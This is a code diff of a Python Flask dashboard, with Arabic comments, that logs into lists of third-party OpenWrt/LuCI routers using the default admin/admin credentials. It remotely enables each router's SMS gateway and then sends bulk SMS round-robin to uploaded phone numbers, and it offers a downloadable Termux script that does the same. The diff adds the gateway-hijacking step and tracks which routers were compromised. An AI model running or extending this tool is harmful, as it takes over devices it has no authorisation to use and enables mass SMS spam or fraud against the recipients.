@@ -1,16 +1,14 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-As3ad Platform - Professional Admin Dashboard (Sequential Round-Robin)
-Fixed: Robust file saving, less strict normalization, better error messages.
+As3ad Platform - Professional Admin Dashboard
+المنطق الأصلي (Login → Enable Gateway → Send) + Rounds + Phones + Texts + Status فوري
 """
 
 import os
 import json
 import time
 import random
-import html
-import urllib.parse
 import re
 import threading
 from datetime import datetime
@@ -26,7 +24,7 @@ except ImportError:
 app = Flask(__name__)
 app.secret_key = "As3ad_Enterprise_Secret_2024"
 
-# ====================== System Files ======================
+# ====================== الملفات ======================
 TARGETS_FILE    = "targets.txt"
 PHONES_FILE     = "phones.txt"
 TEXTS_FILE      = "texts.txt"
@@ -35,13 +33,14 @@ SUCCESS_FILE    = "sms_success.txt"
 OPERATIONS_FILE = "operations.jsonl"
 JOB_STATUS_FILE = "job_status.json"
 
-# ====================== Default Credentials ======================
+# ====================== بيانات الدخول ======================
 DEFAULT_SMS_USER    = "smsuser"
 DEFAULT_SMS_PASS    = "123456"
 DEFAULT_ROUTER_USER = "admin"
 DEFAULT_ROUTER_PASS = "admin"
+TIMEOUT = 15
 
-# ====================== Job state ======================
+# ====================== حالة الجوب ======================
 job_lock = threading.Lock()
 current_job = {
     "running": False, "stop_requested": False,
@@ -55,8 +54,10 @@ def load_json(path, default=None):
     if default is None: default = {}
     if os.path.exists(path):
         try:
-            with open(path, "r", encoding="utf-8") as f: return json.load(f)
-        except Exception: pass
+            with open(path, "r", encoding="utf-8") as f:
+                return json.load(f)
+        except Exception:
+            pass
     return default
 
 def save_json(path, data):
@@ -79,51 +80,35 @@ def append_line(path, line):
         except Exception: pass
 
 def normalize_target(target):
-    """Normalization أكثر مرونة للـ IP:Port"""
-    if not target:
-        return None
+    if not target: return None
     target = str(target).strip()
-    # إزالة http/https و المسافات الزائدة
     target = re.sub(r'^https?://', '', target, flags=re.IGNORECASE).rstrip('/').strip()
     target = target.replace(" ", "")
-    if not target:
-        return None
-    # أخذ أول جزء لو في فواصل
+    if not target: return None
     if ',' in target:
         target = target.split(',')[0].strip()
-    # فصل host و port
     if ':' in target:
         parts = target.rsplit(':', 1)
         host = parts[0].strip()
         port = parts[1].strip()
-        if not host or not port.isdigit():
-            return None
-        port = str(int(port))  # تنظيف الأرقام
-        if not (1 <= int(port) <= 65535):
-            return None
+        if not host or not port.isdigit(): return None
+        port = str(int(port))
+        if not (1 <= int(port) <= 65535): return None
         return f"{host}:{port}"
     else:
-        # بدون بورت → 443
         if re.match(r'^[a-zA-Z0-9\.\-]+$', target):
             return f"{target}:443"
     return None
 
 def normalize_phone(phone):
-    """Normalization أكثر مرونة للأرقام"""
-    if not phone:
-        return None
+    if not phone: return None
     phone = str(phone).strip()
-    # إزالة كل شيء غير رقم أو +
     phone = re.sub(r'[^\d+]', '', phone)
-    if not phone:
-        return None
-    # لو بدأ بـ 00 حوّلها لـ +
+    if not phone: return None
     if phone.startswith("00"):
         phone = "+" + phone[2:]
-    # لازم يكون فيه أرقام كفاية
     digits_only = re.sub(r'\D', '', phone)
-    if len(digits_only) < 7:
-        return None
+    if len(digits_only) < 7: return None
     return phone
 
 def load_checked():
@@ -156,35 +141,103 @@ def load_operations():
                 except Exception: pass
     return ops
 
-# ====================== Router Logic ======================
+# ====================== منطق الراوتر (نفس الأصلي) ======================
 def router_login(session, host, port):
     for protocol in ("https", "http"):
         try:
             base = f"{protocol}://{host}:{port}"
             url = f"{base}/cgi-bin/luci"
-            data = {"luci_username": DEFAULT_ROUTER_USER, "luci_password": DEFAULT_ROUTER_PASS}
-            headers = {"Content-Type": "application/x-www-form-urlencoded", "Origin": base, "Referer": url}
-            r = session.post(url, data=data, headers=headers, timeout=45, allow_redirects=False)
+            data = {
+                "luci_username": DEFAULT_ROUTER_USER,
+                "luci_password": DEFAULT_ROUTER_PASS
+            }
+            headers = {
+                "Content-Type": "application/x-www-form-urlencoded",
+                "Origin": base,
+                "Referer": url,
+                "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36"
+            }
+            r = session.post(url, data=data, headers=headers, timeout=TIMEOUT, allow_redirects=False)
+
             if r.status_code in (301, 302):
                 loc = r.headers.get("Location", "")
                 if "stok=" in loc:
-                    return protocol, loc.split("stok=")[1].split("/")[0].split(";")[0]
+                    stok = loc.split("stok=")[1].split("/")[0].split(";")[0]
+                    return protocol, stok
+
             if r.status_code == 200 and "stok=" in r.url:
-                return protocol, r.url.split("stok=")[1].split("/")[0]
+                stok = r.url.split("stok=")[1].split("/")[0]
+                return protocol, stok
         except Exception:
             continue
     return None, None
 
+def enable_sms_gateway(session, protocol, host, port, stok):
+    """نفس دالة الأصلي بالضبط"""
+    base = f"{protocol}://{host}:{port}"
+    url = f"{base}/cgi-bin/luci/;stok={stok}/admin/services/sms/smsgateway"
+
+    headers = {
+        "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36",
+        "Origin": base,
+        "Referer": url + "/",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+    }
+
+    try:
+        session.get(url + "/", headers=headers, timeout=TIMEOUT)
+    except Exception:
+        pass
+
+    # طريقة 1: multipart
+    try:
+        files = {
+            "cbi.submit": (None, "1"),
+            "cbi.cbe.sms.gateway.enabled": (None, "1"),
+            "cbid.sms.gateway.enabled": (None, "1"),
+            "cbid.sms.gateway.username": (None, DEFAULT_SMS_USER),
+            "cbid.sms.gateway.password": (None, DEFAULT_SMS_PASS),
+            "cbi.apply": (None, "Save & Apply")
+        }
+        r = session.post(url, files=files, headers=headers, timeout=TIMEOUT)
+        if r.status_code == 200 and ("Configuration applied" in r.text or "Applying changes" in r.text or "cbi-apply" in r.text):
+            return True
+    except Exception:
+        pass
+
+    # طريقة 2: form-urlencoded
+    try:
+        data = {
+            "cbi.submit": "1",
+            "cbi.cbe.sms.gateway.enabled": "1",
+            "cbid.sms.gateway.enabled": "1",
+            "cbid.sms.gateway.username": DEFAULT_SMS_USER,
+            "cbid.sms.gateway.password": DEFAULT_SMS_PASS,
+            "cbi.apply": "Save & Apply"
+        }
+        headers2 = headers.copy()
+        headers2["Content-Type"] = "application/x-www-form-urlencoded"
+        r = session.post(url, data=data, headers=headers2, timeout=TIMEOUT)
+        if r.status_code == 200:
+            return True
+    except Exception:
+        pass
+
+    return False
+
 def send_sms(session, protocol, host, port, phone, text):
     url = f"{protocol}://{host}:{port}/cgi-bin/sms_send"
-    clean_text = html.unescape(text)
-    encoded_text = urllib.parse.quote(clean_text)
-    full_url = f"{url}?username={DEFAULT_SMS_USER}&password={DEFAULT_SMS_PASS}&number={phone}&text={encoded_text}"
+    params = {
+        "username": DEFAULT_SMS_USER,
+        "password": DEFAULT_SMS_PASS,
+        "number": phone,
+        "text": text
+    }
     try:
-        r = session.get(full_url, timeout=45)
-        return r.status_code == 200, (r.text or "")[:120]
+        r = session.get(url, params=params, timeout=TIMEOUT)
+        return r.status_code == 200, (r.text or "")[:150]
     except Exception as e:
-        return False, str(e)[:120]
+        return False, str(e)[:150]
 
 # ====================== Job Runner ======================
 def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, selected_targets=None):
@@ -216,22 +269,49 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
             save_json(JOB_STATUS_FILE, current_job)
         return
 
+    # تجهيز الجلسات + كتابة الستاتوس فوراً
     router_sessions = {}
     for t in targets:
         full = normalize_target(t)
         if not full:
+            append_line(CHECKED_FILE, f"{t} | INVALID")
             continue
+
         host, port = full.split(":")
         sess = requests.Session()
         sess.verify = False
+
         proto, stok = router_login(sess, host, port)
-        if stok:
-            router_sessions[t] = {
-                "session": sess, "protocol": proto, "stok": stok,
-                "host": host, "port": port, "alive": True, "sent": 0, "failed": 0
-            }
-        else:
+        if not stok:
+            append_line(CHECKED_FILE, f"{t} | LOGIN FAIL")
             router_sessions[t] = {"alive": False, "sent": 0, "failed": 0}
+            continue
+
+        # تفعيل SMS Gateway
+        enabled = enable_sms_gateway(sess, proto, host, port, stok)
+        if not enabled:
+            time.sleep(1)
+            enabled = enable_sms_gateway(sess, proto, host, port, stok)
+
+        if not enabled:
+            append_line(CHECKED_FILE, f"{t} | GATEWAY FAIL")
+            router_sessions[t] = {"alive": False, "sent": 0, "failed": 0}
+            continue
+
+        time.sleep(1.5)
+
+        # نجح اللوجن والتفعيل
+        append_line(CHECKED_FILE, f"{t} | LOGIN OK")
+        router_sessions[t] = {
+            "session": sess,
+            "protocol": proto,
+            "stok": stok,
+            "host": host,
+            "port": port,
+            "alive": True,
+            "sent": 0,
+            "failed": 0
+        }
 
     phone_idx = 0
 
@@ -251,7 +331,10 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
                 phone = phones_list[phone_idx % len(phones_list)]
                 phone_idx += 1
 
-                text = random.choice(texts_list) if texts_list else f"{i+1}-{rnd}"
+                if texts_list:
+                    text = random.choice(texts_list)
+                else:
+                    text = f"{i+1}-{rnd}"
 
                 with job_lock:
                     current_job["current_target"] = f"{t} (Round {rnd}/{rounds})"
@@ -262,6 +345,8 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
                 if not ok:
                     proto, stok = router_login(rd["session"], rd["host"], rd["port"])
                     if stok:
+                        enable_sms_gateway(rd["session"], proto, rd["host"], rd["port"], stok)
+                        time.sleep(1)
                         rd["protocol"] = proto
                         rd["stok"] = stok
                         ok, err = send_sms(rd["session"], rd["protocol"], rd["host"], rd["port"], phone, text)
@@ -276,8 +361,13 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
 
                 op = {
                     "ts": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-                    "target": t, "seq": i+1, "round": rnd,
-                    "phone": phone, "text": text, "ok": bool(ok), "err": err
+                    "target": t,
+                    "seq": i + 1,
+                    "round": rnd,
+                    "phone": phone,
+                    "text": text,
+                    "ok": bool(ok),
+                    "err": err
                 }
                 append_operation(op)
 
@@ -294,16 +384,19 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
 
             if rnd < rounds and not current_job.get("stop_requested"):
                 with job_lock:
-                    current_job["current_target"] = f"Round {rnd} finished. Waiting for {delay_between_rounds}s..."
+                    current_job["current_target"] = f"Round {rnd} finished. Waiting {delay_between_rounds}s..."
                     save_json(JOB_STATUS_FILE, current_job)
                 time.sleep(delay_between_rounds)
 
     finally:
+        # تحديث الستاتوس النهائي
         for t, rd in router_sessions.items():
             if rd.get("alive") and rd.get("sent", 0) > 0:
                 status = f"SENT {rd['sent']}/{rounds}"
                 append_line(CHECKED_FILE, f"{t} | {status}")
                 append_line(SUCCESS_FILE, f"{t} | {status}")
+            elif not rd.get("alive"):
+                pass  # كان مكتوب مسبقاً LOGIN FAIL أو GATEWAY FAIL
             else:
                 append_line(CHECKED_FILE, f"{t} | FAILED")
 
@@ -312,7 +405,7 @@ def run_round_robin_job(rounds, delay_between_routers, delay_between_rounds, sel
             current_job["current_target"] = ""
             save_json(JOB_STATUS_FILE, current_job)
 
-# ====================== UI ======================
+# ====================== الواجهة ======================
 LOGIN_HTML = """
 <!DOCTYPE html>
 <html lang="en" dir="ltr">
@@ -397,7 +490,6 @@ textarea{resize:vertical;min-height:100px;font-family:monospace}
 .stat-box.ok .n{color:var(--success)}
 .stat-box.fail .n{color:var(--danger)}
 .info{background:#eff6ff;border:1px solid #bfdbfe;color:#1e40af;border-radius:8px;padding:16px;font-size:14px;margin-bottom:24px;line-height:1.5}
-.info a{color:var(--primary);font-weight:600;text-decoration:none}
 .progress-bar{height:8px;background:var(--border);border-radius:4px;overflow:hidden;margin-bottom:16px}
 .progress-bar div{height:100%;background:var(--primary);transition:width .3s ease}
 .targets-list{max-height:400px;overflow-y:auto;border:1px solid var(--border);border-radius:8px;margin-top:12px;background:#f8fafc}
@@ -441,7 +533,6 @@ textarea{resize:vertical;min-height:100px;font-family:monospace}
   <div class="progress-bar"><div id="prog" style="width:0%"></div></div>
   <div class="info" id="statusLine">Status: Idle</div>
 
-  <!-- 1. Targets -->
   <div class="card">
     <div class="card-title">1) Target Routers</div>
     <div class="fg">
@@ -465,7 +556,6 @@ textarea{resize:vertical;min-height:100px;font-family:monospace}
     <div class="targets-list" id="targetsList" style="display:none"></div>
   </div>
 
-  <!-- 2. Phones -->
   <div class="card">
     <div class="card-title">2) Recipient Phone Numbers</div>
     <div class="fg">
@@ -481,7 +571,6 @@ textarea{resize:vertical;min-height:100px;font-family:monospace}
     <div style="font-size:13px;color:var(--muted);margin-top:12px">Currently: <b id="phonesCount" style="color:var(--primary)">0</b> phone number(s)</div>
   </div>
 
-  <!-- 3. Texts -->
   <div class="card">
     <div class="card-title">3) Message Text File (Optional)</div>
     <div class="fg">
@@ -499,10 +588,8 @@ textarea{resize:vertical;min-height:100px;font-family:monospace}
     </div>
   </div>
 
-  <!-- 4. Settings -->
   <div class="card">
     <div class="card-title">4) Sequential Round-Robin Settings</div>
-    
     <div class="row">
       <div class="fg">
         <label>Number of Rounds (Messages per router)</label>
@@ -519,13 +606,11 @@ textarea{resize:vertical;min-height:100px;font-family:monospace}
         <input type="number" id="delayBetweenRounds" value="10" min="1" max="300">
       </div>
     </div>
-    
     <div class="batch-hint">
-      <b>How it works:</b> Router 1 sends 1 SMS, then Router 2 sends 1 SMS... until all routers finish. Then they wait for the "Delay between rounds". This gives each router a long rest while the others are working, preventing any hangs. It also cycles through phone numbers sequentially.
+      <b>How it works:</b> Router 1 sends 1 SMS → Router 2 sends 1 SMS... After all routers finish one round they wait the "Delay between rounds".
     </div>
   </div>
 
-  <!-- 5. Controls -->
   <div class="card">
     <div class="card-title">5) Job Controls</div>
     <div class="btns">
@@ -553,7 +638,6 @@ async function saveTargets(){
     const r = await fetch('/api/save-targets', {method:'POST', body:fd, cache: 'no-store'});
     const d = await r.json();
     if (!r.ok) throw new Error(d.error || 'Server error');
-    
     document.getElementById('targetsInfo').innerText = d.message || '';
     await loadTargetsList();
     refreshStatus();
@@ -569,15 +653,14 @@ async function loadTargetsList(){
     allTargets = d.targets || [];
     checkedTargets = new Map(Object.entries(d.checked || {}));
     renderTargetsList();
-  } catch (err) {
-    console.error(err);
-  }
+  } catch (err) { console.error(err); }
 }
 
 function getStatusBadge(status) {
   if(!status) return `<span class="status-badge sb-none">Untested</span>`;
-  if(status.includes('SENT')) return `<span class="status-badge sb-ok">${status}</span>`;
-  if(status.includes('FAIL') || status.includes('TIMEOUT')) return `<span class="status-badge sb-fail">${status}</span>`;
+  if(status.includes('SENT') || status.includes('LOGIN OK')) return `<span class="status-badge sb-ok">${status}</span>`;
+  if(status.includes('LOGIN FAIL') || status.includes('GATEWAY FAIL') || status.includes('FAIL') || status.includes('INVALID')) 
+    return `<span class="status-badge sb-fail">${status}</span>`;
   return `<span class="status-badge sb-warn">${status}</span>`;
 }
 
@@ -659,7 +742,6 @@ async function savePhones(){
     const r = await fetch('/api/save-phones', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({phones}), cache: 'no-store'});
     const d = await r.json();
     if (!r.ok) throw new Error(d.error || 'Server error');
-    
     document.getElementById('phonesInfo').innerText = d.message || '';
     updatePhonesCount();
   } catch (err) {
@@ -739,7 +821,6 @@ async function startJob(){
     const r = await fetch('/api/start', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(body)});
     const d = await r.json();
     if(!r.ok) throw new Error(d.error || 'Error starting job');
-    
     document.getElementById('btnStart').disabled = true;
     document.getElementById('btnStop').disabled = false;
     pollStatus();
@@ -857,13 +938,11 @@ h1{font-size:24px;font-weight:700;margin-bottom:24px}
 
 <div class="wrap">
   <h1>Operations Log</h1>
-  
   <div class="btns">
     <button class="btn btn-outline" onclick="loadLogs()">Refresh</button>
     <button class="btn btn-outline" onclick="exportLogs()">Export Logs</button>
     <button class="btn btn-d" onclick="clearLogs()">Clear Logs</button>
   </div>
-
   <div class="info" id="logsInfo">Loading...</div>
   <div id="logsContainer"></div>
 </div>
@@ -944,7 +1023,6 @@ def logout():
     session.pop("logged_in", None)
     return redirect(url_for("login"))
 
-# ---------- Targets ----------
 @app.route("/api/save-targets", methods=["POST"])
 def api_save_targets():
     try:
@@ -961,38 +1039,29 @@ def api_save_targets():
         rejected = 0
         for l in lines:
             n = normalize_target(l)
-            if n:
-                cleaned.append(n)
-            else:
-                rejected += 1
-        cleaned = list(dict.fromkeys(cleaned))  # إزالة التكرار مع الحفاظ على الترتيب
+            if n: cleaned.append(n)
+            else: rejected += 1
+        cleaned = list(dict.fromkeys(cleaned))
 
         if not cleaned:
-            return jsonify({
-                "error": f"No valid targets found. Rejected {rejected} lines. Check format (ip:port or domain)"
-            }), 400
+            return jsonify({"error": f"No valid targets found. Rejected {rejected} lines."}), 400
 
         with open(TARGETS_FILE, "w", encoding="utf-8") as fh:
             fh.write("\n".join(cleaned) + "\n")
             fh.flush()
-            try:
-                os.fsync(fh.fileno())
-            except Exception:
-                pass
+            try: os.fsync(fh.fileno())
+            except Exception: pass
 
         msg = f"Saved {len(cleaned)} targets"
-        if rejected:
-            msg += f" (rejected {rejected} invalid lines)"
+        if rejected: msg += f" (rejected {rejected})"
         return jsonify({"message": msg, "count": len(cleaned)})
     except Exception as e:
         return jsonify({"error": f"Could not save targets: {str(e)}"}), 500
 
 @app.route("/api/targets")
 def api_targets():
-    targets = load_lines(TARGETS_FILE)
-    return jsonify({"targets": targets, "checked": load_checked()})
+    return jsonify({"targets": load_lines(TARGETS_FILE), "checked": load_checked()})
 
-# ---------- Phones ----------
 @app.route("/api/phones")
 def api_phones():
     return jsonify({"phones": load_lines(PHONES_FILE)})
@@ -1005,33 +1074,25 @@ def api_save_phones():
         rejected = 0
         for p in data.get("phones", []):
             n = normalize_phone(p)
-            if n:
-                cleaned.append(n)
-            else:
-                rejected += 1
+            if n: cleaned.append(n)
+            else: rejected += 1
         cleaned = list(dict.fromkeys(cleaned))
 
         if not cleaned:
-            return jsonify({
-                "error": f"No valid phone numbers found. Rejected {rejected} lines. Need at least 7 digits"
-            }), 400
+            return jsonify({"error": f"No valid phones. Rejected {rejected}."}), 400
 
         with open(PHONES_FILE, "w", encoding="utf-8") as fh:
             fh.write("\n".join(cleaned) + "\n")
             fh.flush()
-            try:
-                os.fsync(fh.fileno())
-            except Exception:
-                pass
+            try: os.fsync(fh.fileno())
+            except Exception: pass
 
         msg = f"Saved {len(cleaned)} phone(s)"
-        if rejected:
-            msg += f" (rejected {rejected} invalid)"
+        if rejected: msg += f" (rejected {rejected})"
         return jsonify({"message": msg, "count": len(cleaned)})
     except Exception as e:
         return jsonify({"error": f"Could not save phones: {str(e)}"}), 500
 
-# ---------- Texts ----------
 @app.route("/api/texts")
 def api_texts():
     return jsonify({"texts": load_lines(TEXTS_FILE)})
@@ -1044,61 +1105,44 @@ def api_save_texts():
         with open(TEXTS_FILE, "w", encoding="utf-8") as fh:
             fh.write("\n".join(cleaned) + "\n")
             fh.flush()
-            try:
-                os.fsync(fh.fileno())
-            except Exception:
-                pass
+            try: os.fsync(fh.fileno())
+            except Exception: pass
         return jsonify({"message": f"Saved {len(cleaned)} text(s)", "count": len(cleaned)})
     except Exception as e:
         return jsonify({"error": f"Could not save texts: {str(e)}"}), 500
 
 @app.route("/api/clear-texts", methods=["POST"])
 def api_clear_texts():
-    if os.path.exists(TEXTS_FILE):
-        os.remove(TEXTS_FILE)
+    if os.path.exists(TEXTS_FILE): os.remove(TEXTS_FILE)
     return jsonify({"status": "cleared"})
 
-# ---------- Logs ----------
 @app.route("/api/logs")
 def api_logs():
     ops = load_operations()
     grouped = {}
     for op in ops:
         target = op.get("target")
-        if not target:
-            continue
+        if not target: continue
         if target not in grouped:
-            grouped[target] = {
-                "target": target, "seq": op.get("seq"), "ts": op.get("ts"),
-                "total_sent": 0, "total_ok": 0
-            }
+            grouped[target] = {"target": target, "seq": op.get("seq"), "ts": op.get("ts"), "total_sent": 0, "total_ok": 0}
         grouped[target]["ts"] = op.get("ts")
         grouped[target]["total_sent"] += 1
-        if op.get("ok"):
-            grouped[target]["total_ok"] += 1
+        if op.get("ok"): grouped[target]["total_ok"] += 1
     result = list(grouped.values())
     result.sort(key=lambda x: x["ts"] or "", reverse=True)
     return jsonify({"logs": result})
 
 @app.route("/api/clear-logs", methods=["POST"])
 def api_clear_logs():
-    if os.path.exists(OPERATIONS_FILE):
-        os.remove(OPERATIONS_FILE)
+    if os.path.exists(OPERATIONS_FILE): os.remove(OPERATIONS_FILE)
     return jsonify({"status": "cleared"})
 
 @app.route("/api/export-logs")
 def api_export_logs():
-    if not os.path.exists(OPERATIONS_FILE):
-        return "No logs available", 404
-    with open(OPERATIONS_FILE, "r", encoding="utf-8") as f:
-        content = f.read()
-    return Response(
-        content,
-        mimetype="application/x-ndjson",
-        headers={"Content-Disposition": "attachment;filename=operations_log.jsonl"}
-    )
+    if not os.path.exists(OPERATIONS_FILE): return "No logs available", 404
+    with open(OPERATIONS_FILE, "r", encoding="utf-8") as f: content = f.read()
+    return Response(content, mimetype="application/x-ndjson", headers={"Content-Disposition": "attachment;filename=operations_log.jsonl"})
 
-# ---------- Job ----------
 @app.route("/api/start", methods=["POST"])
 def api_start():
     if current_job.get("running"):
@@ -1109,8 +1153,7 @@ def api_start():
         phones = []
         for p in data.get("phones", []):
             n = normalize_phone(p)
-            if n:
-                phones.append(n)
+            if n: phones.append(n)
         phones = list(dict.fromkeys(phones))
 
         if not phones:
@@ -1119,10 +1162,8 @@ def api_start():
         with open(PHONES_FILE, "w", encoding="utf-8") as fh:
             fh.write("\n".join(phones) + "\n")
             fh.flush()
-            try:
-                os.fsync(fh.fileno())
-            except Exception:
-                pass
+            try: os.fsync(fh.fileno())
+            except Exception: pass
 
         if not os.path.exists(TARGETS_FILE) or not load_lines(TARGETS_FILE):
             return jsonify({"error": "No targets found. Please save targets first."}), 400
@@ -1151,8 +1192,7 @@ def api_stop():
 @app.route("/api/reset", methods=["POST"])
 def api_reset():
     for f in (CHECKED_FILE, SUCCESS_FILE, JOB_STATUS_FILE):
-        if os.path.exists(f):
-            os.remove(f)
+        if os.path.exists(f): os.remove(f)
     current_job.update({
         "running": False, "stop_requested": False,
         "total": 0, "done": 0, "success": 0, "failed": 0,
@@ -1169,15 +1209,9 @@ def api_status():
 
 @app.route("/api/download-success")
 def api_download_success():
-    if not os.path.exists(SUCCESS_FILE):
-        return "No results available", 404
-    with open(SUCCESS_FILE, "r", encoding="utf-8") as f:
-        content = f.read()
-    return Response(
-        content,
-        mimetype="text/plain",
-        headers={"Content-Disposition": "attachment;filename=sms_success.txt"}
-    )
+    if not os.path.exists(SUCCESS_FILE): return "No results available", 404
+    with open(SUCCESS_FILE, "r", encoding="utf-8") as f: content = f.read()
+    return Response(content, mimetype="text/plain", headers={"Content-Disposition": "attachment;filename=sms_success.txt"})
 
 @app.route("/api/termux-script")
 def api_termux_script():
@@ -1189,15 +1223,15 @@ def api_termux_script():
 
     script = f'''#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# As3ad Admin - Termux Standalone Script (Sequential Round-Robin)
+# As3ad Admin - Termux Standalone
 
-import os, sys, time, random, html, urllib.parse
+import os, sys, time, random
 
 try:
     import requests, urllib3
     urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 except ImportError:
-    print("Please run: pip install requests urllib3")
+    print("pip install requests urllib3")
     sys.exit(1)
 
 PHONES = {json.dumps(phones, ensure_ascii=False)}
@@ -1211,6 +1245,7 @@ ROUTER_PASS = "admin"
 SMS_USER = "smsuser"
 SMS_PASS = "123456"
 TARGETS_FILE = "targets.txt"
+TIMEOUT = 15
 
 def normalize(t):
     t = t.strip()
@@ -1231,8 +1266,9 @@ def login(session, host, port):
             base = f"{{proto}}://{{host}}:{{port}}"
             url = f"{{base}}/cgi-bin/luci"
             r = session.post(url, data={{"luci_username": ROUTER_USER, "luci_password": ROUTER_PASS}},
-                headers={{"Content-Type": "application/x-www-form-urlencoded", "Origin": base, "Referer": url}},
-                timeout=45, allow_redirects=False, verify=False)
+                headers={{"Content-Type": "application/x-www-form-urlencoded", "Origin": base, "Referer": url,
+                         "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36"}},
+                timeout=TIMEOUT, allow_redirects=False, verify=False)
             if r.status_code in (301, 302):
                 loc = r.headers.get("Location", "")
                 if "stok=" in loc:
@@ -1242,13 +1278,46 @@ def login(session, host, port):
         except: continue
     return None, None
 
+def enable_sms_gateway(session, protocol, host, port, stok):
+    base = f"{{protocol}}://{{host}}:{{port}}"
+    url = f"{{base}}/cgi-bin/luci/;stok={{stok}}/admin/services/sms/smsgateway"
+    headers = {{
+        "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36",
+        "Origin": base, "Referer": url + "/",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+    }}
+    try: session.get(url + "/", headers=headers, timeout=TIMEOUT)
+    except: pass
+    try:
+        files = {{
+            "cbi.submit": (None, "1"),
+            "cbi.cbe.sms.gateway.enabled": (None, "1"),
+            "cbid.sms.gateway.enabled": (None, "1"),
+            "cbid.sms.gateway.username": (None, SMS_USER),
+            "cbid.sms.gateway.password": (None, SMS_PASS),
+            "cbi.apply": (None, "Save & Apply")
+        }}
+        r = session.post(url, files=files, headers=headers, timeout=TIMEOUT)
+        if r.status_code == 200 and ("Configuration applied" in r.text or "Applying changes" in r.text or "cbi-apply" in r.text):
+            return True
+    except: pass
+    try:
+        data = {{
+            "cbi.submit": "1", "cbi.cbe.sms.gateway.enabled": "1", "cbid.sms.gateway.enabled": "1",
+            "cbid.sms.gateway.username": SMS_USER, "cbid.sms.gateway.password": SMS_PASS, "cbi.apply": "Save & Apply"
+        }}
+        headers2 = headers.copy()
+        headers2["Content-Type"] = "application/x-www-form-urlencoded"
+        r = session.post(url, data=data, headers=headers2, timeout=TIMEOUT)
+        if r.status_code == 200: return True
+    except: pass
+    return False
+
 def send_sms(session, proto, host, port, phone, text):
     url = f"{{proto}}://{{host}}:{{port}}/cgi-bin/sms_send"
-    clean_text = html.unescape(text)
-    encoded_text = urllib.parse.quote(clean_text)
-    full_url = f"{{url}}?username={{SMS_USER}}&password={{SMS_PASS}}&number={{phone}}&text={{encoded_text}}"
+    params = {{"username": SMS_USER, "password": SMS_PASS, "number": phone, "text": text}}
     try:
-        r = session.get(full_url, timeout=45, verify=False)
+        r = session.get(url, params=params, timeout=TIMEOUT, verify=False)
         return r.status_code == 200, (r.text or "")[:120]
     except Exception as e:
         return False, str(e)[:120]
@@ -1258,49 +1327,58 @@ def main():
     if not targets:
         print("Please create targets.txt first")
         return
-    
+
     router_sessions = {{}}
     for t in targets:
         full = normalize(t)
         host, port = full.split(":")
         s = requests.Session(); s.verify = False
         proto, stok = login(s, host, port)
-        if stok:
-            router_sessions[t] = {{"session": s, "protocol": proto, "host": host, "port": port, "alive": True}}
-        else:
+        if not stok:
             router_sessions[t] = {{"alive": False}}
-            print(f"[-] Failed to login: {{t}}")
+            print(f"[-] Login fail: {{t}}")
+            continue
+        enabled = enable_sms_gateway(s, proto, host, port, stok)
+        if not enabled:
+            time.sleep(1)
+            enabled = enable_sms_gateway(s, proto, host, port, stok)
+        if not enabled:
+            router_sessions[t] = {{"alive": False}}
+            print(f"[-] Gateway enable fail: {{t}}")
+            continue
+        time.sleep(1.5)
+        router_sessions[t] = {{"session": s, "protocol": proto, "host": host, "port": port, "alive": True}}
+        print(f"[+] Ready: {{t}}")
 
     phone_idx = 0
-    print(f"Starting {{ROUNDS}} rounds across {{len(targets)}} routers...")
+    print(f"\\nStarting {{ROUNDS}} rounds across {{len(targets)}} routers...")
 
     for rnd in range(1, ROUNDS + 1):
         print(f"--- Round {{rnd}}/{{ROUNDS}} ---")
         for i, t in enumerate(targets):
-            rd = router_sessions[t]
-            if not rd["alive"]: continue
-            
+            rd = router_sessions.get(t)
+            if not rd or not rd.get("alive"): continue
+
             phone = PHONES[phone_idx % len(PHONES)]
             phone_idx += 1
-            
             text = random.choice(TEXTS) if TEXTS else f"{{i+1}}-{{rnd}}"
-            
+
             ok, err = send_sms(rd["session"], rd["protocol"], rd["host"], rd["port"], phone, text)
-            
             if not ok:
                 proto, stok = login(rd["session"], rd["host"], rd["port"])
                 if stok:
+                    enable_sms_gateway(rd["session"], proto, rd["host"], rd["port"], stok)
+                    time.sleep(1)
                     rd["protocol"] = proto
                     ok, err = send_sms(rd["session"], rd["protocol"], rd["host"], rd["port"], phone, text)
                 if not ok:
                     rd["alive"] = False
-            
+
             status = "OK" if ok else "FAIL"
             print(f"  [{{status}}] {{t}} -> {{phone}} | {{text}}")
-            
             if i < len(targets) - 1:
                 time.sleep(DELAY_BETWEEN_ROUTERS)
-                
+
         if rnd < ROUNDS:
             time.sleep(DELAY_BETWEEN_ROUNDS)
 
@@ -1309,11 +1387,7 @@ def main():
 if __name__ == "__main__":
     main()
 '''
-    return Response(
-        script,
-        mimetype="text/x-python",
-        headers={"Content-Disposition": "attachment;filename=router_tester_termux.py"}
-    )
+    return Response(script, mimetype="text/x-python", headers={"Content-Disposition": "attachment;filename=router_tester_termux.py"})
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 10000))
